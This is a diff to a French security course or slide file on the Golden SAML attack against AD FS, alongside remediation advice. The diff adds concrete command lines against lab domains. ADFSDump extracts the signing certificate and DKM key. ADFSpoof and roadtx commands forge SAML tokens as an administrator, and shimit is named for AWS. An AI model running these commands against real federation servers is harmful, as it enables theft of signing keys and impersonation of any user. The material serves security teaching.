@@ -28,6 +28,7 @@ sections:
       - "**Parade** : migrer hors ADFS (Entra ID natif), rotation des certificats, serveur ADFS en Tier 0."
   - titre: Outils
     points:
-      - "`ADFSDump` (Mandiant / Douglas Bienstock) — certificat + clé DKM"
-      - "mimikatz / PoC Golden SAML pour la forge"
-      - "Contexte historique : SolarWinds (2020)"
+
+      - "Sur le serveur AD FS, avec le compte de service (base WID) : `ADFSDump.exe /domain:domaine.lab /server:adfs01.domaine.lab` (Mandiant) — certificat de signature chiffré et clé DKM sortent."
+      - "Forger : `python ADFSpoof.py -b EncryptedPfx.bin DkmKey.bin dump` déchiffre le PFX, puis `python ADFSpoof.py -b EncryptedPfx.bin DkmKey.bin -s sts.domaine.lab o365 --upn administrateur@domaine.lab --objectguid {GUID}` (ou `saml2 --endpoint https://app.domaine.lab/saml --nameid administrateur@domaine.lab --rpidentifier monapp --assertions '…'`)."
+      - "Maintenu : `roadtx decryptadfskey EncryptedPfx.bin DkmKey.bin -o pfx` puis `roadtx samltoken -c cert.pem -k key.pem -i federated.domaine.lab --upn administrateur@domaine.lab -g <GUID>` ; `shimit` (CyberArk) pour la console AWS."
